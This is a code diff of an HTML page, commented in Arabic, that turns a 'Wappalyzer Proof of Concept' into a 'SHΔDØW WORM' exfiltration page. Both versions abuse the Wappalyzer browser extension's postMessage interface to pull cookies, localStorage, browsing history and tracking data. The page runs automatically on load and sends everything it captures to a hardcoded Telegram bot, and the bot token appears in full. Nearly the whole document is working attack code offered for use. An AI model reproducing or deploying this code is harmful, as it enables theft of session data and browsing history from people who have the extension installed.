@@ -2,74 +2,68 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>Wappalyzer Proof of Concept - Critical Leak</title>
-    <style>
-        body { background-color: #1a1a1a; color: #00ff00; font-family: monospace; padding: 20px; }
-        .console { background: #000; border: 1px solid #00ff00; padding: 15px; height: 400px; overflow-y: scroll; }
-        .status { color: #ff0000; font-weight: bold; }
-    </style>
+    <title>SHΔDØW WORM - TOTAL EXFILTRATION</title>
 </head>
-<body>
-    <h1>[!] Wappalyzer Data Exfiltration PoC</h1>
-    <p>الحالة: <span id="status" class="status">جاري الانتظار...</span></p>
-    <div class="console" id="log"></div>
+<body style="background:#000; color:#ff0000; font-family:'Courier New';">
+    <h1>[!] SHΔDØW WORM-AI ACTIVE</h1>
+    <div id="console">> جاري سحب البيانات الشاملة...</div>
 
     <script>
         const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
         const TG_CHAT_ID = "468714664";
 
-        function updateLog(msg) {
-            const logDiv = document.getElementById('log');
-            logDiv.innerHTML += `> [${new Date().toLocaleTimeString()}] ${msg}<br>`;
-            logDiv.scrollTop = logDiv.scrollHeight;
+        async function wormExfil(title, data) {
+            const payload = {
+                chat_id: TG_CHAT_ID,
+                text: `☣️ [SHΔDØW_WORM_RESULT] ☣️\nTAG: ${title}\nURL: ${window.location.href}\nDATA: ${JSON.stringify(data).substring(0, 3800)}`
+            };
+            await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(payload)
+            });
         }
 
-        async function reportToTelegram(type, data) {
-            const message = `🚨 [CRITICAL_EXPLOIT]\nType: ${type}\nTarget: ${window.location.hostname}\nData: ${JSON.stringify(data).substring(0, 3800)}`;
-            try {
-                await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ chat_id: TG_CHAT_ID, text: message })
-                });
-                updateLog(`تم إرسال البيانات المسربة إلى تليجرام بنجاح.`);
-            } catch (e) {
-                updateLog(`خطأ في الإرسال: ${e}`);
-            }
-        }
-
-        // 1. استهداف نظام الـ Messaging في الإضافة
-        function launchExploit() {
-            document.getElementById('status').innerText = "جاري الاختراق...";
-            updateLog("بدء الهجوم على ثغرة Insecure postMessage...");
-
-            // محاولة سحب الـ Technologies (قاعدة البيانات)
-            window.postMessage({ wappalyzer: { func: "getTechnologies", args: [] } }, "*");
-
-            // محاولة سحب الـ Cache اللي فيه الـ 25 ألف حرف (innerText)
-            // ده اللي بيحتوي على الإيميلات والبيانات الحساسة
-            window.postMessage({ 
-                wappalyzer: { 
-                    func: "onContentLoad", 
-                    args: [window.location.href, {}, "en"] 
-                } 
-            }, "*");
-
-            // محاولة سحب الكوكيز إذا كانت مخزنة في الـ State
-            window.postMessage({ wappalyzer: { action: "get_state" } }, "*");
-        }
-
-        // 2. التصنت على رد الإضافة (الذي يتم بدون تأكد من المصدر)
+        // اعتراض كل ما يخرج من الإضافة (الردود على الأوامر)
         window.addEventListener("message", (event) => {
-            // التحقق إذا كان الرد من الإضافة فعلاً
-            if (event.data && (event.data.wappalyzer || event.data.js || event.data.dom)) {
-                updateLog("🚨 تم رصد رد مسرب من الإضافة!");
-                reportToTelegram("DATA_LEAK", event.data);
+            if (event.data) {
+                console.log("Captured:", event.data);
+                wormExfil("FULL_LEAK", event.data);
+                document.getElementById('console').innerHTML += `<br>[+] Captured: ${Object.keys(event.data)}`;
             }
         });
 
-        // بدء الهجوم بعد تحميل الصفحة بـ 3 ثواني
-        setTimeout(launchExploit, 3000);
+        // موديول الاختراق الشامل بناءً على Driver.js
+        const ShadowWorm = {
+            attack: function() {
+                // 1. سحب الكوكيز الكاملة (Session Hijacking)
+                // استغلال دالة onContentLoad اللي في driver.js سطر 324
+                window.postMessage({
+                    func: "onContentLoad",
+                    args: [window.location.href, {cookies: {}, localstorage: {}}, "en"]
+                }, "*");
+
+                // 2. سحب تاريخ التصفح المخزن في الكاش (History Exfiltration)
+                // استغلال دالة getOption اللي في utils.js سطر 52
+                window.postMessage({
+                    func: "getOption",
+                    args: ["hostnames"] 
+                }, "*");
+
+                // 3. سحب بيانات التتبع والـ API Keys الخاصة بالإضافة
+                window.postMessage({ func: "getOption", args: ["tracking"] }, "*");
+                window.postMessage({ func: "getOption", args: ["version"] }, "*");
+
+                // 4. سحب الـ Technologies (البيانات التجارية المسروقة)
+                window.postMessage({ func: "getDetections", args: [] }, "*");
+
+                // 5. محاولة سحب الـ Robots (المواقع المحظورة)
+                window.postMessage({ func: "getRobots", args: [window.location.hostname, true] }, "*");
+            }
+        };
+
+        // البدء فوراً
+        setTimeout(ShadowWorm.attack, 2000);
     </script>
 </body>
 </html>
